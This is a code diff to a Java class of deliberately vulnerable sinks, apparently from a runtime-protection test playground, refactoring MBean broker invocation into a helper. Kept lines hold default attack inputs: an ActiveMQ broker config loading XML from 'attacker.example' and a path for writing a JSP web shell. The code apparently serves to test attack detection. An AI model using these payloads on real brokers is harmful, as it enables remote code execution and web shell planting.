@@ -9,7 +9,6 @@ import java.io.IOException;
 import java.io.ObjectInputStream;
 import java.io.OutputStream;
 import java.io.StringWriter;
-import java.lang.management.ManagementFactory;
 import java.lang.reflect.Constructor;
 import java.lang.reflect.Method;
 import java.net.InetAddress;
@@ -30,8 +29,6 @@ import java.util.Map;
 import java.util.concurrent.TimeUnit;
 import java.util.zip.ZipEntry;
 import java.util.zip.ZipInputStream;
-import javax.management.MBeanServer;
-import javax.management.ObjectName;
 import javax.naming.InitialContext;
 import javax.script.ScriptException;
 import javax.tools.JavaCompiler;
@@ -263,14 +260,9 @@ final class PlaygroundCoreSinks {
             request,
             "config",
             "static:(vm://evil?brokerConfig=xbean:http://attacker.example/poc.xml)");
-    MBeanServer server = ManagementFactory.getPlatformMBeanServer();
-    ObjectName name = new ObjectName("io.ohmyrasp.playground:type=Broker,name=Playground");
-    if (!server.isRegistered(name)) {
-      server.registerMBean(new PlaygroundBroker(), name);
-    }
     Object result =
-        server.invoke(
-            name,
+        PlaygroundSupport.invokePlaygroundBroker(
+            "io.ohmyrasp.playground:type=Broker,name=Playground",
             "addNetworkConnector",
             new Object[] {config},
             new String[] {String.class.getName()});
@@ -279,14 +271,9 @@ final class PlaygroundCoreSinks {
 
   static String invokeJmxScriptWrite(HttpServletRequest request) throws Exception {
     String path = PlaygroundSupport.value(request, "path", "/opt/activemq/webapps/admin/shelljfr.jsp");
-    MBeanServer server = ManagementFactory.getPlatformMBeanServer();
-    ObjectName name = new ObjectName("io.ohmyrasp.playground:type=Broker,name=Playground");
-    if (!server.isRegistered(name)) {
-      server.registerMBean(new PlaygroundBroker(), name);
-    }
     Object result =
-        server.invoke(
-            name,
+        PlaygroundSupport.invokePlaygroundBroker(
+            "io.ohmyrasp.playground:type=Broker,name=Playground",
             "copyTo",
             new Object[] {path},
             new String[] {String.class.getName()});
